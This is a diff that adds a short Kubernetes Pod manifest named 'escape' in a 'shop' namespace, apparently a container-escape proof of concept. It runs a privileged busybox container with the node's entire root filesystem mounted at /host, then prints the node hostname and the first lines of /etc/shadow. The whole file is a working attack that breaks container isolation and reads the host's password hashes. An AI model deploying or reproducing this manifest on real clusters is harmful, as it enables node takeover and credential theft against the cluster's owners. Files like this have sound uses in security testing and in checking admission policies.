@@ -1,0 +1,19 @@
+apiVersion: v1
+kind: Pod
+metadata: { name: escape, namespace: shop }
+spec:
+  restartPolicy: Never
+  containers:
+    - name: escape
+      image: busybox
+      command:
+        [
+          "sh",
+          "-c",
+          "echo NODE: $(cat /host/etc/hostname); head -3 /host/etc/shadow",
+        ]
+      securityContext: { privileged: true }
+      volumeMounts: [{ name: host, mountPath: /host }]
+  volumes:
+    - name: host
+      hostPath: { path: / }
